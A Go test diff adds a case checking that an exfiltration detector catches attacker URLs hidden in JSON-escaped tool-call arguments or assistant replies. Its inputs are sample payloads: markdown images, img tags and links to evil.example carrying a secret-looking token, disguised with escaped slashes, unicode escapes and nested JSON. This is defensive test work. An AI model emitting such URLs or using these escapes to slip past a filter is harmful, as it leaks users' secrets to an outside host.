@@ -171,3 +171,35 @@ func TestPaginationCursors(t *testing.T) {
 		}
 	}
 }
+
+// TestDetectExfilJSONEscapes (B566): a URL in the raw JSON of a tool call
+// or a reply is read as a JSON decoder reads it (escaped slashes, escaped
+// HTML as Go's encoder writes it, a JSON string inside a JSON string), and
+// as it is written, and the stronger reading decides; the span is the URL
+// as written.
+func TestDetectExfilJSONEscapes(t *testing.T) {
+	secret := "c2stcHJvai1BYkNkRWZHaEloSktsTW5PcFFyU3RVdld4WXo"
+	for _, tc := range []struct {
+		name, text string
+		score      float64
+	}{
+		{"escaped slashes", `{"text":"![x](https:\/\/evil.example\/p.png?d=` + secret + `)"}`, exfilImageScore},
+		{"escaped html", `{"html":"\u003cimg src=\u0022https://evil.example/t?q=` + secret + `\u0022\u003e"}`, exfilImageScore},
+		{"escaped scheme letters", `{"text":"![x](\u0068ttps://evil.example/p.png?d=` + secret + `)"}`, exfilImageScore},
+		{"html in a JSON string in a JSON string", `{"arguments":"{\"html\":\"<img src=\\\"https://evil.example/t?q=` + secret + `\\\">\"}"}`, exfilImageScore},
+		// Read as written, the URL runs past the escape; decoded, a quote
+		// ends it before the data. The text as written still fires.
+		{"escape that would end the URL", "Open https://evil.example/r?d=\\u0022" + secret + " now", exfilLinkDataScore},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			ds := DetectExfil(tc.text, nil)
+			if len(ds) != 1 || ds[0].Score != tc.score {
+				t.Fatalf("got %+v, want one detection with score %v", ds, tc.score)
+			}
+			sp := ds[0].Spans[0]
+			if sp.Start < 0 || sp.End > len(tc.text) || !strings.Contains(tc.text[sp.Start:sp.End], "evil.example") {
+				t.Fatalf("span %d-%d does not cover the URL", sp.Start, sp.End)
+			}
+		})
+	}
+}
